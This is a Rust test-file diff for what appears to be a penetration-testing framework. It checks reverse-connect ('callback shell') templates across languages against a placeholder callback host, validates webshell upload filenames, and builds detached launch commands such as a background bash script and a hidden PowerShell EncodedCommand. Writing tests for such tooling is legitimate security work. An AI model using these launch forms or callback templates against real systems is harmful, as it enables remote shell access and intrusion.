@@ -5034,6 +5034,40 @@ fn entry_exec_render_markers_cookies_and_notes() {
     assert_eq!(v4["output"], "NO-MARKERS-HERE");
     assert_eq!(v4["note"], "输出起 marker 未命中——返回全 body");
 
+    // 空 marker = 视同缺席（`find("")` 恒命中 0 会把全输出切成空——真实
+    // 入口有声明空串形态，如裸回显 JSP；回归锁 2026-12-07 实弹实录）。
+    let blank = crate::model::EntryExec {
+        param: "c".to_string(),
+        place: crate::model::entry_exec_place::QUERY.to_string(),
+        encode: crate::model::entry_exec_encode::RAW.to_string(),
+        out_prefix: Some(String::new()),
+        out_suffix: Some(String::new()),
+    };
+    let (url4b, srv4b) = spawn_exec_endpoint(1, "GCSH_OK".to_string());
+    let eid4b = engine
+        .entry_add(
+            Some(&t.target_id),
+            "entry",
+            "blank-markers",
+            &url4b,
+            None,
+            BTreeMap::new(),
+            None,
+            None,
+            Some(blank),
+        )
+        .unwrap()["entry_id"]
+        .as_str()
+        .unwrap()
+        .to_string();
+    let v4b = engine.entry_exec(&eid4b, "id", None, None).unwrap();
+    let _ = srv4b.join().unwrap();
+    assert_eq!(
+        v4b["output"], "GCSH_OK",
+        "空串 marker 不得吃掉全输出（裸回显入口）"
+    );
+    assert!(v4b.get("note").is_none(), "空 marker = 无切取声明");
+
     // 域检面：exec 缺席入口 / cmd 空 / cmd 超帽。
     let (url5, _srv5) = spawn_exec_endpoint(1, "x".to_string());
     let eid5 = engine
@@ -9868,4 +9902,361 @@ fn seed_gd_templates_render_clean() {
             "{lang} 渲染产物残留占位符"
         );
     }
+}
+
+// ---------------------------------------------------------------------------
+// CS 回连引擎臂（种子门禁 + 纯函数契约——引擎态/会话 e2e 归 tool_tests）
+// ---------------------------------------------------------------------------
+
+/// 种子渲染完整性门禁：seeds/language/*/cs.tmpl 必须全量过 cs_render_template，
+/// 且种子目录与投放形态表（CS_LANG_LAUNCH）**双向对齐**——单侧新增即红
+/// （表在册种子缺席 = cs_launch 模板缺席；种子在册表不认 = cs_launch 诚实
+/// 拒——两者都是「种子与投放契约脱节」类回归，CI 即红不进实弹）。
+#[test]
+fn seed_cs_templates_render_clean() {
+    let root = Path::new(env!("CARGO_MANIFEST_DIR")).join("seeds/language");
+    let mut langs: Vec<String> = std::fs::read_dir(&root)
+        .expect("读 seeds/language 目录")
+        .filter_map(|e| e.ok())
+        .map(|e| e.path())
+        .filter(|p| p.is_dir() && p.join("cs.tmpl").is_file())
+        .map(|p| p.file_name().unwrap().to_string_lossy().to_string())
+        .collect();
+    langs.sort(); // read_dir 顺序是平台细节，断言与报告需确定性
+    assert!(langs.len() >= 8, "种子回连语言目录数异常: {langs:?}");
+    let table: Vec<&str> = crate::model::CS_LANG_LAUNCH.iter().map(|e| e.0).collect();
+    for lang in &langs {
+        assert!(
+            table.contains(&lang.as_str()),
+            "种子 {lang}/cs.tmpl 不在投放形态表（CS_LANG_LAUNCH）——cs_launch 会诚实拒；补表或删种子"
+        );
+    }
+    for t in &table {
+        assert!(
+            langs.iter().any(|l| l == t),
+            "投放形态表在册 {t} 缺种子 cs.tmpl——cs_render/cs_launch 会模板缺席；补种子或删表"
+        );
+    }
+    for lang in &langs {
+        let path = root.join(lang).join("cs.tmpl");
+        let tmpl = std::fs::read_to_string(&path)
+            .unwrap_or_else(|e| panic!("读种子模板 {}: {e}", path.display()));
+        let out = super::cshell::cs_render_template(&tmpl, "10.0.0.1", 4444, "tok12345678")
+            .unwrap_or_else(|e| panic!("种子 {lang}/cs.tmpl 渲染失败: {e}"));
+        for ph in crate::model::CS_PLACEHOLDERS {
+            assert!(
+                !out.contains(&format!("{{{ph}}}")),
+                "{lang} 渲染产物残留占位符 {{{ph}}}"
+            );
+        }
+        assert!(out.contains("10.0.0.1"), "{lang} 渲染产物缺回连地址嵌入");
+        assert!(out.contains("4444"), "{lang} 渲染产物缺回连口嵌入");
+        assert!(out.contains("tok12345678"), "{lang} 渲染产物缺 token 嵌入");
+        assert!(
+            out.len() <= 4 * 1024,
+            "{lang} 渲染产物 {} 字节超帽（≤4096——exec-drop base64 后须进执行通道命令帽）",
+            out.len()
+        );
+        // GC1 协议纪律三钉（执行件侧逐包核对——魔数/帧魔数/输出自帽缺一
+        // 就是「能回连不能干活」的半截执行件）。
+        assert!(out.contains("GC1 "), "{lang} 缺问候行魔数 GC1");
+        assert!(out.contains("GC2 "), "{lang} 缺结果帧魔数 GC2");
+        assert!(out.contains("65536"), "{lang} 缺输出自帽 65536");
+    }
+}
+
+/// asp 包复合形态门禁：标记行（`<!--GC_PS_BEGIN-->`）之后的尾部必须与
+/// powershell/cs.tmpl **逐字节同源**（README 承诺——触发面摘尾写的临时
+/// .ps1 就是这批字节；两件漂移 = asp 投放出来的执行件没经过渲染门禁）。
+#[test]
+fn seed_asp_cs_stager_tail_is_powershell_verbatim() {
+    let root = Path::new(env!("CARGO_MANIFEST_DIR")).join("seeds/language");
+    let asp = std::fs::read_to_string(root.join("asp").join("cs.tmpl")).expect("读 asp/cs.tmpl");
+    let ps = std::fs::read_to_string(root.join("powershell").join("cs.tmpl"))
+        .expect("读 powershell/cs.tmpl");
+    const MARKER: &str = "<!--GC_PS_BEGIN-->";
+    let at = asp
+        .find(MARKER)
+        .unwrap_or_else(|| panic!("asp/cs.tmpl 缺标记行 {MARKER}——触发面摘尾失效"));
+    let tail = asp[at + MARKER.len()..].trim_start_matches(['\r', '\n']);
+    assert_eq!(
+        tail, ps,
+        "asp/cs.tmpl 标记尾与 powershell/cs.tmpl 漂移——触发面写出的 .ps1 不再是门禁过的那批字节"
+    );
+    // 标记行全文只出现一次：触发面代码用拼接字面量避开自匹配——若有人
+    // 把代码里的字面量改成连续形态，InStr 会先命中自己的代码（摘尾错位）。
+    assert_eq!(
+        asp.matches(MARKER).count(),
+        1,
+        "标记行 {MARKER} 在 asp/cs.tmpl 出现多次——InStr 摘尾会命中错位"
+    );
+}
+
+/// cs_render_template 契约（cs_render/cs_launch 共用真相源）：三占位符
+/// 全渲染 / 未知占位符 loud 拒 / 缺占位符 loud 拒 / 渲染后为空拒 / 超帽拒。
+#[test]
+fn cs_render_template_contract() {
+    let ok = super::cshell::cs_render_template(
+        "connect('{callback_host}', {callback_port}); auth('{token}')",
+        "10.1.2.3",
+        8443,
+        "tok-12345678",
+    )
+    .unwrap();
+    assert_eq!(
+        ok, "connect('10.1.2.3', 8443); auth('tok-12345678')",
+        "三占位符全渲染"
+    );
+    // 未知占位符（模板手编 typo 在投放前被看见）。
+    let e = super::cshell::cs_render_template(
+        "x {callback_host} {evil} {token}",
+        "h",
+        1,
+        "tok-12345678",
+    )
+    .unwrap_err();
+    assert!(e.contains("未知占位符") && e.contains("evil"), "got: {e}");
+    // 缺一枚（callback_port 缺席）。
+    let e = super::cshell::cs_render_template("x {callback_host} {token}", "h", 1, "tok-12345678")
+        .unwrap_err();
+    assert!(
+        e.contains("缺占位符") && e.contains("callback_port"),
+        "got: {e}"
+    );
+    // 渲染后为空（全占位符模板 + 空值域不可能——host/port/token 都非空；
+    // 空模板直接空）。
+    let e = super::cshell::cs_render_template("", "h", 1, "tok-12345678").unwrap_err();
+    assert!(e.contains("缺占位符"), "空模板先撞缺占位符: {e}");
+    // 超帽（4KB——exec-drop base64 后须进执行通道命令帽）。
+    let big = format!("{}{{callback_host}}", "x".repeat(5 * 1024));
+    let e = super::cshell::cs_render_template(
+        &format!("{big} {{callback_port}} {{token}}"),
+        "h",
+        1,
+        "tok-12345678",
+    )
+    .unwrap_err();
+    assert!(e.contains("超帽"), "got: {e}");
+}
+
+/// 回连值域校验纯函数：callback_host / token / filename / field 边界——
+/// 直替进模板引号语境的字符面 + 路径穿越面。
+#[test]
+fn cs_validate_value_domains() {
+    // host：IP / 域名 / IPv6 字面方括号放行；引号/空白/反斜杠/花括号拒。
+    for ok in ["10.0.0.1", "edge.example.com", "[::1]", "host-7.internal"] {
+        super::cshell::cs_validate_host(ok).unwrap_or_else(|e| panic!("host {ok} 应放行: {e}"));
+    }
+    for bad in ["", "a b", "host'x", "host\\x", "{host}", "x\ny"] {
+        let e = super::cshell::cs_validate_host(bad).unwrap_err();
+        assert!(e.contains("callback_host"), "host {bad:?} 拒因: {e}");
+    }
+    // host 超长（>253）。
+    let long = "a".repeat(254);
+    assert!(super::cshell::cs_validate_host(&long).is_err());
+    // token：8..=64 字母数字 _ -；短/长/空白/引号拒。
+    assert!(super::cshell::cs_validate_token("tok12345").is_ok());
+    assert!(super::cshell::cs_validate_token("a1b2c3d4e5f6_A-B").is_ok());
+    assert!(
+        super::cshell::cs_validate_token("short7").is_err(),
+        "7 字符拒"
+    );
+    assert!(super::cshell::cs_validate_token(&"x".repeat(65)).is_err());
+    assert!(
+        super::cshell::cs_validate_token("tok 1234").is_err(),
+        "空白拒"
+    );
+    assert!(
+        super::cshell::cs_validate_token("tok'1234").is_err(),
+        "引号拒"
+    );
+    // filename：普通名放行；穿越/隐藏/分隔符/引号拒。
+    assert!(super::cshell::cs_validate_filename("gc_probe.php").is_ok());
+    assert!(
+        super::cshell::cs_validate_filename("a b.php").is_ok(),
+        "空格放行（校验器只拒分隔符/引号/保留字符）"
+    );
+    for bad in [
+        ".hidden.php",
+        "..x.php",
+        "a/b.php",
+        "a\\b.php",
+        "a?b",
+        "a'b",
+    ] {
+        assert!(
+            super::cshell::cs_validate_filename(bad).is_err(),
+            "filename {bad:?} 应拒"
+        );
+    }
+    // field：上传面文件字段名——字母数字与 _ . -。
+    assert!(super::cshell::cs_validate_field("f").is_ok());
+    assert!(super::cshell::cs_validate_field("file_up-1.x").is_ok());
+    for bad in ["a b", "a/b", "a'b", ""] {
+        assert!(
+            super::cshell::cs_validate_field(bad).is_err(),
+            "field {bad:?} 应拒"
+        );
+    }
+}
+
+/// cs_host_ip 地址形态归一（出口地址探测的输入面）：裸 IP / scheme:// /
+/// IP:port / 路径 query 尾巴 / IPv6 方括号；域名形态不解析（None）。
+#[test]
+fn cs_host_ip_forms() {
+    let ip = |s: &str| super::cshell::cs_host_ip(s).map(|i| i.to_string());
+    assert_eq!(ip("10.0.0.7").as_deref(), Some("10.0.0.7"));
+    assert_eq!(ip("10.0.0.7:8080").as_deref(), Some("10.0.0.7"));
+    assert_eq!(
+        ip("http://10.0.0.7:8080/upload.php").as_deref(),
+        Some("10.0.0.7")
+    );
+    assert_eq!(
+        ip("https://10.0.0.7/x?y=1#frag").as_deref(),
+        Some("10.0.0.7")
+    );
+    assert_eq!(ip("[::1]:4444").as_deref(), Some("::1"));
+    assert_eq!(ip("http://[::1]:8080/x").as_deref(), Some("::1"));
+    assert_eq!(ip("example.com"), None, "域名不解析——显式传 callback_host");
+    assert_eq!(ip("http://example.com/x"), None);
+    assert_eq!(ip(""), None);
+}
+
+/// cs_trigger_from_echo 回显路径解析：带目录回显采信（echo 臂）/ 同目录
+/// 回显不采信（走 derived 推导）/ 文件系统绝对路径不采信 / `./` 前缀归一。
+#[test]
+fn cs_trigger_from_echo_forms() {
+    // 带目录回显 → 相对路径采信。
+    assert_eq!(
+        super::cshell::cs_trigger_from_echo("saved: uploads/gc.php ok", "gc.php").as_deref(),
+        Some("uploads/gc.php")
+    );
+    // 深目录 + 尾随内容边界。
+    assert_eq!(
+        super::cshell::cs_trigger_from_echo("moved to var/site/gc.php!", "gc.php").as_deref(),
+        Some("var/site/gc.php")
+    );
+    // 同目录回显（文件名即全路径）→ 不采信（derived 推导兜底）。
+    assert_eq!(
+        super::cshell::cs_trigger_from_echo("saved: gc.php", "gc.php"),
+        None
+    );
+    // `./` 前缀归一后同名 → 不采信。
+    assert_eq!(
+        super::cshell::cs_trigger_from_echo("ok ./gc.php", "gc.php"),
+        None
+    );
+    // 文件系统绝对路径 → 不采信（Web 可达地址须显式 trigger_url）。
+    assert_eq!(
+        super::cshell::cs_trigger_from_echo("written /var/www/gc.php", "gc.php"),
+        None
+    );
+    // 文件名不在场 → None。
+    assert_eq!(
+        super::cshell::cs_trigger_from_echo("no mention here", "gc.php"),
+        None
+    );
+}
+
+/// cs_launch_cmds 双壳命令形态：sh 直形态（nohup 脱管 + 解释器点名——
+/// bash 包点名 bash 不是 sh）+ cmd 壳 EncodedCommand（解码回 UTF-16LE
+/// 验 Start-Process 形态 + 引号包裹路径带空格不变形）+ 不支持组合诚实拒
+/// + 投放形态词表全量在册（cs_launch_mode::ALL 消费面）。
+#[test]
+fn cs_launch_cmds_shapes() {
+    // sh 壳：bash 包点名 bash（dash 无 /dev/tcp——包名即解释器承诺）。
+    let (interp, launch) = Engine::cs_launch_cmds("bash", "/tmp/gc.sh", "sh").unwrap();
+    assert!(
+        interp.contains("command -v bash") && interp.contains("GCSH_OK"),
+        "预检形态: {interp}"
+    );
+    assert_eq!(
+        launch, "nohup bash '/tmp/gc.sh' >/dev/null 2>&1 </dev/null &",
+        "sh 壳拉起形态（三流重定向脱管）"
+    );
+    // python 包解释器探测瀑布（python3 优先回落 python）。
+    let (interp, _) = Engine::cs_launch_cmds("python", "/tmp/gc.py", "sh").unwrap();
+    assert!(
+        interp.contains("command -v python3 || command -v python"),
+        "python 解释器探测: {interp}"
+    );
+    // cmd 壳：EncodedCommand 解码回脚本——外层命令行零引号，路径带空格稳。
+    let (interp, launch) =
+        Engine::cs_launch_cmds("powershell", "C:\\win tmp\\gc.ps1", "cmd").unwrap();
+    assert_eq!(interp, "where powershell >nul 2>&1 && echo GCSH_OK");
+    let enc = launch
+        .strip_prefix("powershell -NoProfile -WindowStyle Hidden -EncodedCommand ")
+        .expect("cmd 壳拉起形态: {launch}");
+    use base64::Engine as _;
+    let raw = base64::engine::general_purpose::STANDARD
+        .decode(enc)
+        .expect("EncodedCommand base64");
+    let units: Vec<u16> = raw
+        .chunks_exact(2)
+        .map(|c| u16::from_le_bytes([c[0], c[1]]))
+        .collect();
+    let script = String::from_utf16(&units).expect("UTF-16LE 脚本");
+    assert!(
+        script.contains("Start-Process -WindowStyle Hidden -FilePath 'powershell'"),
+        "cmd 壳脚本形态: {script}"
+    );
+    assert!(
+        script.contains("-File \"C:\\win tmp\\gc.ps1\""),
+        "路径带空格在内层引号里不变形: {script}"
+    );
+    // 不支持组合诚实拒（jsp/asps 是 Web 容器解析形态——没有进程拉起臂）。
+    let e = Engine::cs_launch_cmds("jsp", "/tmp/gc.jsp", "sh").unwrap_err();
+    assert!(e.contains("sh 壳下无 jsp"), "got: {e}");
+    let e = Engine::cs_launch_cmds("asp", "C:\\x\\gc.asp", "cmd").unwrap_err();
+    assert!(e.contains("cmd 壳下无 asp"), "got: {e}");
+    // 投放形态词表全量在册（cs_launch_mode::ALL 消费——新形态落表即被
+    // 这里看见，漏 modes.contains 分支的语言包不会静默进投放）。
+    for mode in crate::model::cs_launch_mode::ALL {
+        assert!(
+            crate::model::CS_LANG_LAUNCH
+                .iter()
+                .any(|(_, _, ms)| ms.contains(&mode)),
+            "投放形态 {mode} 无任何语言包支持——ALL 词表与表脱节"
+        );
+    }
+}
+
+/// 载荷分发事件面稳态静默回归锁（2026-12-07 spam bug）：未启用且未监听
+/// 的稳态 tick 不发迁移事件——旧实现把 (None, None) 当迁移，disabled 期间
+/// 每 ~300ms 发一条 `payload.server {"action":"stopped"}` 灌审计流。启停
+/// 各发一次的迁移语义 + 稳态零事件，双臂钉死。
+#[test]
+fn payload_server_steady_state_emits_no_events() {
+    let env = make_env(None);
+    let engine = engine_at(&env, None, no_estop());
+
+    // 臂一：从未启用的稳态——同步 tick ×2 + 让 background supervisor 过
+    // 两个周期，全程零事件。
+    engine.payload_server_tick();
+    engine.payload_server_tick();
+    std::thread::sleep(Duration::from_millis(700));
+    let n = read_event_lines(&env)
+        .iter()
+        .filter(|e| e["type"] == crate::model::event_type::PAYLOAD_SERVER)
+        .count();
+    assert_eq!(n, 0, "未启用稳态 tick 发迁移事件（spam 回归）");
+
+    // 臂二：启用→停用恰好各一次迁移事件——稳态（含后续空转 tick）不再
+    // 重复；estop 解绑同语义（只在真解绑时发一次）。
+    engine.payload_serve(true, Some(0)).unwrap();
+    engine.payload_server_tick(); // bind → listening 一次
+    engine.payload_serve(false, None).unwrap();
+    engine.payload_server_tick(); // unbind → stopped 一次
+    engine.payload_server_tick();
+    std::thread::sleep(Duration::from_millis(700));
+    let actions: Vec<String> = read_event_lines(&env)
+        .iter()
+        .filter(|e| e["type"] == crate::model::event_type::PAYLOAD_SERVER)
+        .filter_map(|e| e["payload"]["action"].as_str().map(str::to_string))
+        .collect();
+    assert_eq!(
+        actions,
+        vec!["listening".to_string(), "stopped".to_string()],
+        "启停各一次迁移事件，稳态零事件: {actions:?}"
+    );
 }
